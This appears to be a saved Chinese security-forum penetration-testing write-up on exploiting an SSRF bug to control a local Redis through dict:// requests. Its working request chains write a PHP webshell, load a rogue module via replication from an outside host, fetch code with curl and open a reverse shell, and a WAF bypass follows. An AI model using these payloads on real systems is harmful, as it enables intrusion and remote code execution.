@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通过 SSRF 操作 Redis 主从复制写 Webshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通过 SSRF 操作 Redis 主从复制写 Webshell</h1>
+
+<div class="meta">
+
+作者：R3start
+
+<br>
+
+发布时间：2020-05-09 19:54:57
+
+<br>
+
+浏览：17511
+
+&nbsp;&nbsp;
+
+评论：47
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通过 SSRF 操作 Redis 主从复制写 Webshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-09 19:54:57</span>
+<span class="meta_comments"><a href="articles-56339.html#comments">47</a></span>
+                        <span class="meta_author"><a href="members-profile-12999.html" title="R3start" rel="author" class="article-meta-data"><i class="fa fa-user"></i>R3start</a></span>
+                        <span class="meta_eyes">17511</span>
+                        <span class="meta_thumbs_up">14</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+十篇想看的文章中就有八篇是这样的。&nbsp; &nbsp;真鸡儿烦人，连续签到了差不多一年还是这样，没办法只能先水上去了。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200509191327e32145a6082689.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509191327e32145a6082689.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+自己转载自己公开的文章应该不会被 ban 吧？<br>
+<br>
+Author : R3start and 曲云杰<br>
+<br>
+2020年4月1日19:57:37<br>
+<br>
+<strong><font size="5">废话</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">说起来很巧，这篇文章早就写完了，当时写完的时候并没有发出去，因为本想着等曲老板的其他东西一起，结果第二天发现安恒他们发了一篇差不多的文章，看样子源码几乎是一致或者大部分相似的，当时真的觉得太巧了，安全圈是真的小，2333333 不过能见识到大家不同方面的思考和渗透思路， 还是觉得是挺有意思的，于是将这篇文章部分内容发出来，一起学习交流一下。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">这篇文章可能会比较啰嗦，因为我会把我踩过的坑都写上，最后才会写成功的操作。</p><br>
+<font size="5"><strong>起因</strong></font><p style="line-height: 30px; text-indent: 2em; text-align: left;">连麦搞域搞的头发昏的时候遇到了问题，在群里提问经几位大佬慷慨指点后准备撤退继续肝，却被曲老板逮住了我这个失踪人口，经曲老板一顿指点和教育后说，空了帮忙看套 TP5 二开的程序，目前审出来了几个问题：任意文件读取 、SSRF、还有一个反序列化。但是反序列化还在研究，让我帮忙看看 SSRF 能不能利用 ，还特意提了一下网站依赖 Redis 运行，无密码，绑定在 127.0.0.1。我嘴上说着不要，我要学习，手里却不老实的点了进去...(先上源码、先上源码)</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">SSRF 的点是没有做任何过滤，经典的 SSRF 漏洞代码</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091926aac56e437c055726.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091926aac56e437c055726.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">起了一个 NC , 测试一下支持的协议，随手测试一下相对熟悉的 dict 协议发现支持，而且知道目标的 curl 版本是 7.64.1，那就好办了。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">不过还是按照老规矩，还是先把这个 SSRF&nbsp;&nbsp;支持的协议，属于什么类型摸清楚。</p><ul><li><p style="line-height: 30px; text-indent: 2em; text-align: left;">经测试发现还支持:http、https、gopher、telnet 等协议。</p></li><li><p style="line-height: 30px; text-indent: 2em; text-align: left;">SSRF 的类型为无状态型 SSRF ，即不管你请求的端口是否开放、协议是否支持、网站是否能访问 返回的状态都是一样的，你无法通过它扫描端口开放情况和使用 file 协议读取本地信息。</p></li><li><p style="line-height: 30px; text-indent: 2em; text-align: left;">不支持 302 跳转。</p></li></ul><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919267f5ff2ee07a5db06.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919267f5ff2ee07a5db06.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<font size="5"><strong>踩坑</strong></font><p style="line-height: 30px; text-indent: 2em; text-align: left;">由于系统是曲老板自己搭建的，redis 运行权限底，无法写定时任务和私钥，而且要求最好只写 webshell 。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">所以首先使用 DICT 协议随手往跟目录写出了一个文本，查看版本和压缩情况。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">1.使用 DICT 协议添加一条测试记录</p><div id="code0"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/set:xxxxxxxxxxxxxxxxxx:1111111111111</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">2.设置保存路径</p><div id="code1"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dir:/www/wwwroot/</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">3.设置保存文件名</p><div id="code2"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dbfilename:1.txt</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">4.保存</p><div id="code3"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/save</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">查看 1.txt 内容发现 redis 数据没有被压缩，版本为 5.0.8</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20050919277e65ac24214d381b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919277e65ac24214d381b.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">我们都天真的以为游戏结束了，可当我尝试写于 &lt;?php phpinfo();?&gt;&nbsp;&nbsp;发现 &lt;&gt;、"" 被实体编码了！！！ ? 问号更是直接截断！</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919270dc84dedd43292d5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919270dc84dedd43292d5.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">尝试使用双 url 编码，写入 Redis 后的数据是被解码一次后的 url 编码！失败了。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091927c43b7609f91ede7f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091927c43b7609f91ede7f.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">想起曾经在 DVP 被抓去出 CTF 题的时候，遇到过类似的场景&nbsp;&nbsp;<a href="https://mp.weixin.qq.com/s/vCZWTOmBg8k8gAE3yJfedQ" target="_blank">DVP_CTF_WEB_Writeup</a> 。 </p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919279f5b7bb769bbea9e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919279f5b7bb769bbea9e.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">于是使用的 unicode 编码，发现写入后依旧是 Unicode 编码后的数据，所以还是失败了！！</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919270dc84dedd43292d5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919270dc84dedd43292d5.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">后续又测试了多种方式均未成功，人都快疯了！然后尝试使用 gopher 协议操作Redis ，但是测试发现 ，竟然无法操作目标 Redis 也无法通过 Gopher 协议触发 302 跳转，仅能单独的发送一个 gopher 协议请求 ，啥都干不了...</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509192793d3a37ec71ed1db.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509192793d3a37ec71ed1db.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">突然想到还有一位任意文件下载的漏洞</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509192758a73977960deb64.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509192758a73977960deb64.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">漏洞是 readfile 触发的应该支持 302 跳转，测试发现支持 302 跳转，但是只支持 http/s 协议，尝试使用 302 跳转，跳到支持 dict 协议的 SSRF 漏洞点再写一遍 ，(此时还是不死心，其实这跟我发送的 GET 请求毫无区别) 不过倒是可以利用这个点扫端口。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509192793d3a37ec71ed1db.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509192793d3a37ec71ed1db.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">陷入了困境，虽然写文章的时候没几句话，但是尝试了 N 种方式都没有绕过简直快疯掉，不想搞的时候，想等曲老板的反序列化，结果他搞的反序列化一会说可以，一会说不行....真的是，我还等着看 payload 呢。</p><font size="5"><strong>爬坑</strong></font><p style="line-height: 30px; text-indent: 2em; text-align: left;">写出的时候发现是 redis 5.x 的版本，突然想起可能存在主从复制的 RCE 漏洞，但是它绑定在了 127.0.0.1 端口我们无法链接，所以也无法使用网上公开的各种脚本工具，但是大概看过代码或者了解过这个漏洞的应该都知道触发的关键原因，是通过主从的命令同步远端的恶意扩展然后编译出 .so 文件，然后加载触发。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">突然闪过一个想法，那我是不是可以通过 SSRF 手动触发主从复制 RCE 的漏洞？看一下主从命令的解释:</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919278af455c73ef0e825.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919278af455c73ef0e825.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">有戏！，从属服务器会从主服务器同步数据！来重新审视一下我们的目的和遇到的问题。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">最终的目的：往目标写一个 WEBSHELL<br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">遇到的问题：关键符号被转移</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">我们知道通过 redis-cli 写入特殊字符在双引号里面是不会被转义的！所以我们可以尝试通过主从的模式写入webshell ，redis 主从 RCE 打的多了应该会发现和遇到很多奇奇怪怪的问题，有时候甚至会把 redis 打瘫掉！！!&nbsp;&nbsp;所以不到万不得已，不建议直接打主从。</p><font size="4"><strong>本地复现</strong></font><p style="line-height: 30px; text-indent: 2em; text-align: left;"> 本地启动一个 redis&nbsp;&nbsp;，服务器启动一个 redis</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">本地 redis&nbsp;&nbsp;只有一个 test 键，值为 localhost</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919472bcd847ea70e969e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919472bcd847ea70e969e.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">服务器 redis 新建了一个 phpshell 的键 值为 &lt;?php phpinfo();?&gt;</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091947b3ab07618c687715.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091947b3ab07618c687715.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">在本地 redis 设置远程服务器 redis 服务器为主服务器，同步远程服务器 redis 的内容</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091947ecbe84ed9582853a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091947ecbe84ed9582853a.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">设置成功以后，即使当前没有任何数据，也无法写入任何数据也无所谓，因为这时本地的 redis 正在开始同步主 redis 的数据了</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005091947b8e8bb7227e8439d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091947b8e8bb7227e8439d.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">然后常规的设置路径和写出就行了</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091947b7179d7195b87e4d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091947b7179d7195b87e4d.png" class="size-full visible animated" width="362px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">写出的 webshell 完整无损</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509194738a53828592bd53c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509194738a53828592bd53c.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<strong><font size="4">通过靶机 SSRF 复现</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">1.连接远程主服务器</p><div id="code4"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/slaveof:r3start.net:2323</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">2.设置保存路径</p><div id="code5"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dir:/www/wwwroot/</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">3.设置保存文件名</p><div id="code6"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dbfilename:test.php</code></pre></div><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">4.保存</p><div id="code7"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/save</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">完美，成功写出，突然感觉简单的一批，浪费我一天时间。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919472856f70fe7f1a296.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919472856f70fe7f1a296.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">还有最后一步很重要！结束后要断开主从不然目标无法对 Redis 进行写操作 (可以设置写入)</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">5.断开主从</p><div id="code8"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/slaveof:no:one</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">其实目标是 Redis 5.X 的完全可以通过 SSRF 手动复现主从复制 RCE 但是有一定的风险，所以并没有对目标操作，而选择写 Webshell 这个比较稳的方法。</p><strong><font size="5">通过 SSRF 触发 Redis 主从 RCE</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">本地和靶机测试了半天都能花式 Getshell ，结果打目标的时候目标没有权限写 web 目录，只好使用这个风险较大的操作了。这里使用 SSRF&nbsp;&nbsp;触发 Redis 主从 RCE 的时候使用了最简单、方便、快捷的方法。</p>手动转发<p style="line-height: 30px; text-indent: 2em; text-align: left;">先来看一下网上公开脚本的执行流程，代码很长，只看一段，<a href="https://github.com/n0b0dyCN/redis-rogue-server/blob/master/redis-rogue-server.py" target="_blank">脚本地址</a>，大概就是连接主服务器，然后就是设置名字和导出再加载，至于本机是如何伪造恶意的主 redis 服务和载入恶意 so 文件 的代码则在前面，这里只是简单的手动转发，所以可以直接跳过。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509194977850a2183f330a9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509194977850a2183f330a9.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">更直观的方法，使用 NC 看此脚本做了什么。</p><div id="code9"><pre><code>python3 redis-rogue-server.py&nbsp;&nbsp;--rhost=自己VPS公网IP --rport=8789 --lhost=自己VPS公网IP --lport=8377<br>
+ ​<br>
+ nc -lvp 8789</code></pre></div><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091949b50d1a5c0ad45747.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091949b50d1a5c0ad45747.png" class="size-full visible animated" width="341px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">这就很明了了，最简单的利用方法，自己 nc 监听一个端口，然后使用脚本打自己的 nc 然后自己通过 SSRF 再目标上执行，每执行一次就在 nc 中回一次车就行了... 但不要太着急，必须要等到脚本有反应了再执行下一句命令，因为在导出 exp.so 时，脚本需要伪造恶意主服务端并加载 exp.so ，然后从服务器进行拉取需要点时间。如：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091950706c789ac374007a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091950706c789ac374007a.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<strong><font size="5">SSRF 触发主从反弹 shell</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">操作也是很平常的操作，如同你在 redis-cli 中操作一样</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">1.连接远程主服务器</p><div id="code10"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/slaveof:r3start.net:8379</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">2.设置保存文件名</p><div id="code11"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dbfilename:exp.so</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">3.载入 exp.so</p><div id="code12"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/MODULE:LOAD:./exp.so</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">4.断开主从</p><div id="code13"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/SLAVEOF:NO:ONE</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">5.恢复原始文件名</p><div id="code14"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/config:set:dbfilename:dump.rdb</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">6.执行命令</p><div id="code15"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/system.exec:'curl x.x.x.x/x'</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">7.反弹 shell</p><div id="code16"><pre><code>/api/test/http_get?url=dict://127.0.0.1:6379/system.rev:x.x.x.x:8887</code></pre></div><p style="line-height: 30px; text-indent: 2em; text-align: left;">打目标站完美复现</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091951e3e8a6c73ea5b3f5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091951e3e8a6c73ea5b3f5.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<br>
+<strong><font size="5">绕过宝塔 WAF 拦截反序列化 RCE</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">真尼玛是一波五六七八折，SSRF 调通了，曲老板那边的反序列化也调通了，结果他妈打另外几个目标发现存在宝塔？？？居然给拦截了 ，测试发现拦截了 dict 、phar 等触发漏洞的协议，拦截规则为 :&nbsp;&nbsp;协议+ :/ 就拦截</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509195124d04b2dee989f9a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509195124d04b2dee989f9a.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<strong><font size="5">思路一</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">通过在关键位置不断 fuzz 填充字符，寻找不影响正常运行的空字符，但又能绕过宝塔的规则，如：dict$x$://、dict:$x$//、dict$x$//、dict:$x$/、dict:$x$ 等位置不断填充编码尝试。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">反正跑了上百万个包，跑到我 php 都崩溃掉了，也没跑出来，放弃。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509194797fdaade2a52d004.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509194797fdaade2a52d004.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<strong><font size="5">思路二</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">通过协议绕过，因为目标是基于 Thinkphp 5.0.24 二开的，而且接收参数时使用 request<br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">所以想着尝试遍历一波所有协议，看看有没有宝塔不拦截，但又能使用的协议。很幸运，还真有。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">把 GET 参数使用 POST 方式传输，依旧被宝塔拦截</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/200509195108cd3d861e9338c4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200509195108cd3d861e9338c4.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">然后对请求协议进行爆破后发现 PUT 、DELETE 协议可以正常使用，而且宝塔不会拦截。于是就那么简单绕过了？</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/20050919529ce38128b2b34038.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919529ce38128b2b34038.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">然后反序列化正常打</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20050919523659a15f3253d6dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20050919523659a15f3253d6dc.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">最终结果，反序列话打起来还真麻烦。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="monospace "></font></p><div class="wp-caption aligncenter"><font face="monospace "><a href="https://www.t00ls.com/attachments/month_2005/2005091953dac2efdd276f4245.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005091953dac2efdd276f4245.png" class="size-full visible animated" width="480px"></a></font></div><font face="monospace "><br>
+</font><p></p><br>
+<strong><font size="5">结束</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">奇奇怪怪的站搞多了就会发现，渗透就是一直让你不断掉坑里，你自己要不断的想办法爬出来并记住它，然后下次遇到直接绕过它的过程。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">TCV:5&nbsp; &nbsp;&nbsp;&nbsp;//上等级，看文章！冲冲冲~</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/29/99_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12999.html"><span>R3start</span></a><span class="posts">7篇文章</span><span class="posts">85篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">此人是个没技术的屌丝，希望能多结交几个志同道合的朋友。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
